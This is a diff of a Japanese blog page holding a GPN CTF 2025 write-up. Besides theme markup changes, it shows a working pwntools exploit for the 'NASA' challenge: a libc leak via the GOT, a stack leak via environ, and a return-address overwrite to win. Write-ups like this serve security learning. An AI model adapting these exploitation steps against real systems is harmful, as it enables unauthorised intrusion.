@@ -1,97 +1,121 @@
+
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ja" data-theme="dark">
 
 <head>
-    <title>Figaro&#x27;s Blog</title>
+    <meta charset="UTF-8"><meta http-equiv="Content-Security-Policy"
+content="default-src 'self';font-src 'self' data:;img-src 'self' https://* data:;media-src 'self';style-src 'self';frame-src player.vimeo.com https://www.youtube-nocookie.com;connect-src 'self';script-src 'self'">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="base" content="https://figaro-san.github.io">
+
     
-    <meta http-equiv="content-type" content="text/html; charset=utf-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-    <meta name="robots" content="noodp"/>
+    <title>Figaro&#39;s Blog • GPN CTF 2025 Writeup</title>
+
+    
+    
+        <link rel="icon" href="https://figaro-san.github.io/butterfly.jpg"/>
+    
+    
+
+    
+    
+
+    
+    
+    
+        
+            <link rel="stylesheet" href="https://figaro-san.github.io/custom_subset.css?h=0b9535a28bc3d5bf2321">
+        
+    
+
+    
+        <link rel="stylesheet" href="https://figaro-san.github.io/giallo.css?h=9293c4e140e8ce94448f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/main.css?h=bb64d60212f7ef93597f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/skins/lavender.css?h=31ee0a710ed660d122f6" />
+
+    <meta name="color-scheme" content="dark" />
+        <meta name="description" content="" />
+        <meta property="og:description" content="" />
+
+    
+
+    <meta property="og:title" content="GPN CTF 2025 Writeup" />
+    <meta property="og:type" content="article" />
+
+    
+<meta property="og:locale" content="ja_JP" />
+
+    <meta property="og:url" content="https://figaro-san.github.io/gpn-ctf-2025/" /><meta property="og:site_name" content="Figaro&#39;s Blog">
     <meta name="google-site-verification" content="g4e1f-rfOGwL8eft4txNmLdl2trU4nFIKvIdVoXx6V8" />
 
-    <link rel="stylesheet" href="https://figaro-san.github.io/style.css">
-    <link rel="stylesheet" href="https://figaro-san.github.io/color/green.css">
+</head>
 
-        <link rel="stylesheet" href="https://figaro-san.github.io/color/background_dark.css">
-    
-    <link rel="stylesheet" href="https://figaro-san.github.io/font-hack-subset.css">
 
-    <meta name="description" content="">
-
-    <meta property="og:description" content="">
-    <meta property="og:title" content="Figaro's Blog">
-    <meta property="og:type" content="article">
-    <meta property="og:url" content="https://figaro-san.github.io/gpn-ctf-2025/">
-
-    <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:description" content="">
-    <meta name="twitter:title" content="Figaro's Blog">
-    <meta property="twitter:domain" content="figaro-san.github.io">
-    <meta property="twitter:url" content="https://figaro-san.github.io/gpn-ctf-2025/">
-
-        <link rel="shortcut icon" type="image&#x2F;x-icon" href="/butterfly.jpg">
-    
-    </head>
-
-<body class="">
-<div class="container">
-    
-    <header class="header">
-        <div class="header__inner">
-            <div class="header__logo">
-                    
-                <a href="https://figaro-san.github.io" style="text-decoration: none;">
-                    <div class="logo">
-                      
-                            Figaro&#x27;s Blog
-                        
-                    </div>
-                </a>
-            </div>
+<body dir="ltr">
+    <a href="#main-content" id="skip-link">コンテンツにスキップ</a>
+    <header>
+    <nav class="navbar">
+        <div class="nav-title">
+            <a class="home-title" href="https://figaro-san.github.io/">Figaro&#39;s Blog</a>
         </div>
+            <div class="nav-navs">
+                <ul>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/tags/">tags
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/whoami/">whoami
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/about/">about
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/links/">links
+                                </a>
+                            </li>
+                        <li class="menu-icons-container">
+                        <ul class="menu-icons-group">
+                            
+
+                            
+                            
+
+                            </ul>
+                    </li>
+                </ul>
+            </div>
+        
+    </nav>
+</header>
+
+    <div class="content" id="main-content">
 
         
         
-                <nav class="menu">
-            <ul class="menu__inner">
-                <li class="active"><a href="https://figaro-san.github.io">blog</a></li>
-            
-                <li><a href="https://figaro-san.github.io/tags">tags</a></li>
-            
-                <li><a href="https://figaro-san.github.io/whoami">whoami</a></li>
-            
-                <li><a href="https://figaro-san.github.io/about">about</a></li>
-            
-                <li><a href="https://figaro-san.github.io/links">links</a></li>
-            </ul>
-        </nav>
-    
-    
-        
-    </header>
-    
 
-    <div class="content">
-        
-    <div class="post">
-        
-    <h1 class="post-title"><a href="https://figaro-san.github.io/gpn-ctf-2025/">GPN CTF 2025 Writeup</a></h1>
-    <div class="post-meta-inline">
-        
-    <span class="post-date">
-            2025-06-27
-        </span>
 
-    </div>
 
-    
-        <span class="post-tags-inline">
-                :: tags:&nbsp;
-                <a class="post-tag" href="https://figaro-san.github.io/tags/ctf/">#CTF</a></span>
-    
 
-        <div class="post-content">
-            <h2 id="suimasen-mian-idesu">すいません。眠いです。</h2>
+
+<main>
+    <article class="h-entry">
+        <h1 class="p-name article-title">
+            GPN CTF 2025 Writeup
+        </h1>
+        <data class="u-url u-uid" value="https://figaro-san.github.io/gpn-ctf-2025/"></data>
+
+        <ul class="meta"><span class="hidden p-author h-card">
+<a rel="author" href="https://figaro-san.github.io" class="u-url " title=""></a>
+</span>
+<li><time class="dt-published" datetime="2025-06-27">27 6月 2025</time></li><li title="2743 文字"><span class='separator' aria-hidden='true'>•</span>5 分の読了時間</li><li class="tag"><span class='separator' aria-hidden='true'>•</span>Tags:&nbsp;</li><li class="tag"><a class="p-category" href="https://figaro-san.github.io/tags/ctf/">CTF</a></li>
+        </ul><section class="e-content body"><h2 id="suimasen-mian-idesu">すいません。眠いです。</h2>
 <p>眠いので適当な文章を書いています。すいません推敲していません。</p>
 <hr />
 <h2 id="nasa">NASA</h2>
@@ -99,7 +123,7 @@
 どうやらASanの所為で、<code>option</code>変数はshadow stackにあり、実際のスタックには無いため、このアドレスは参考にならないという話だった。<br />
 競技中はASanのShadow Stackをずっと掘っており、全く違うことをしていたと気づいて横転した。<br />
 とりあえずlibcを使うexploitなので、dockerがホストしている環境のlibcを解析する。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>docker cp aa9c9cc2a66e:/lib/x86_64-linux-gnu/libc.so.6 .</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>docker cp aa9c9cc2a66e:/lib/x86_64-linux-gnu/libc.so.6 .</span></span></code></pre>
 <p>これで手元にlibcが落ちてくるからpwntoolsに食わせる。<br />
 2の<code>read</code>で<code>elf.got['system']</code>を送信して<code>system</code>のアドレスをリーク。(なぜか<code>puts</code>等ではうまくlibc baseが算出出来なかったがASanが悪さをしている?)<br />
 リークした<code>system</code>から、相対オフセットを引くことでlibcベースがリーク。<br />
@@ -109,7 +133,7 @@ libcベースがリークしたことによって<code>environ</code>の位置�
 どうやら<code>environ</code>は環境変数へのポインタの配列、これの先頭を持つポインタらしい。<br />
 これらポインタの配列はスタックに配置されるため、これからアドレス下位に下がっていくと、現在のスタックフレームを参照できたりするらしい。<br />
 <code>environ</code>でスタックのアドレスをリークした後、GDBでスタックを除き、リークした値と、mainのリターンアドレスとの差を計算してみる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>これはexploit実行時に、environが持つアドレスとしてリークしたもの</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>これはexploit実行時に、environが持つアドレスとしてリークしたもの</span></span>
 <span class="giallo-l"><span>environ: 7ffc22e40388</span></span>
 <span class="giallo-l"></span>
 <span class="giallo-l"><span>pwndbg&gt; x/50gx $rsp</span></span>
@@ -144,112 +168,112 @@ libcベースがリークしたことによって<code>environ</code>の位置�
 <span class="giallo-l"><span>0x7ffc22e40358 —▸ 0x612e61a60245 (_start+37) ◂— hlt </span></span></code></pre>
 <p><code>0x7ffc22e40388 - 0x7ffc22e40258 = 0x130</code>より差は<code>0x130</code>だった。<br />
 つまり、<code>read</code>で<code>environ</code>を読んだ時に出てくるアドレスから<code>0x130</code>を引いた値がリターンアドレスの位置になるため、あとは<code>write</code>でそこに<code>win</code>のアドレスを書き込んで<code>exit</code>で終了すれば<code>win</code>が実行される。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
-<span class="giallo-l"><span>context</span><span style="color: #89DDFF;">.</span><span>log_level</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">error</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">./nasa</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#libc = elf.libc</span></span>
-<span class="giallo-l"><span>libc</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">./libc.so.6</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = process(&#39;./nasa&#39;)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">localhost</span><span style="color: #89DDFF;">&#39;,</span><span style="color: #FF9E64;"> 1337</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
+<span class="giallo-l"><span>context</span><span class="z-15">.</span><span>log_level</span><span class="z-15"> = &#39;</span><span class="z-20">error</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">./nasa</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#libc = elf.libc</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">./libc.so.6</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = process(&#39;./nasa&#39;)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">localhost</span><span class="z-15">&#39;,</span><span class="z-33"> 1337</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>addr_of_option</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">strip</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>addr_of_win</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">strip</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;">.</span><span>address</span><span style="color: #89DDFF;"> =</span><span> addr_of_win</span><span style="color: #89DDFF;"> -</span><span> elf</span><span style="color: #89DDFF;">.</span><span>sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">win</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">]</span></span>
+<span class="giallo-l"><span>addr_of_option</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span><span class="z-15">.</span><span class="z-13">strip</span><span class="z-18">()</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>addr_of_win</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span><span class="z-15">.</span><span class="z-13">strip</span><span class="z-18">()</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15">.</span><span>address</span><span class="z-15"> =</span><span> addr_of_win</span><span class="z-15"> -</span><span> elf</span><span class="z-15">.</span><span>sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">win</span><span class="z-15">&#39;</span><span class="z-18">]</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;binary base: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">address</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;option: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">addr_of_option</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;win: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">addr_of_win</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;binary base: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">address</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;option: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">addr_of_option</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;win: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">addr_of_win</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">2</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">got</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">system</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">encode</span><span style="color: #9ABDF5;">())</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">2</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;</span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">got</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">system</span><span class="z-15">&#39;</span><span class="z-18">])</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-15">.</span><span class="z-13">encode</span><span class="z-18">())</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>leaked_system</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recv</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">12</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>libc</span><span style="color: #89DDFF;">.</span><span>address</span><span style="color: #89DDFF;"> =</span><span> leaked_system</span><span style="color: #89DDFF;"> -</span><span> libc</span><span style="color: #89DDFF;">.</span><span>sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">system</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">]</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;libc base: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">address</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>leaked_system</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recv</span><span class="z-18">(</span><span class="z-33">12</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-15">.</span><span>address</span><span class="z-15"> =</span><span> leaked_system</span><span class="z-15"> -</span><span> libc</span><span class="z-15">.</span><span>sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">system</span><span class="z-15">&#39;</span><span class="z-18">]</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;libc base: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-25">address</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">2</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvlines</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">environ</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">encode</span><span style="color: #9ABDF5;">())</span></span>
-<span class="giallo-l"><span>retaddr_address</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recv</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">12</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;"> -</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">130</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">2</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvlines</span><span class="z-18">(</span><span class="z-33">2</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;</span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-25">sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">environ</span><span class="z-15">&#39;</span><span class="z-18">])</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-15">.</span><span class="z-13">encode</span><span class="z-18">())</span></span>
+<span class="giallo-l"><span>retaddr_address</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recv</span><span class="z-18">(</span><span class="z-33">12</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span><span class="z-15"> -</span><span class="z-24"> 0x</span><span class="z-33">130</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvlines</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">1</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">retaddr_address</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">} {</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">addr_of_win</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">encode</span><span style="color: #9ABDF5;">())</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">3</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvlines</span><span class="z-18">(</span><span class="z-33">2</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">1</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;</span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">retaddr_address</span><span class="z-18">)</span><span class="z-24">} {</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">addr_of_win</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-15">.</span><span class="z-13">encode</span><span class="z-18">())</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">3</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvall</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">decode</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">latin-1</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">))</span></span></code></pre><h2 id="note-editor">Note Editor</h2>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvall</span><span class="z-18">()</span><span class="z-15">.</span><span class="z-13">decode</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">latin-1</span><span class="z-15">&#39;</span><span class="z-18">))</span></span></code></pre><h2 id="note-editor">Note Editor</h2>
 <p>プログラムを読み解いていく。noteの構造体は以下。</p>
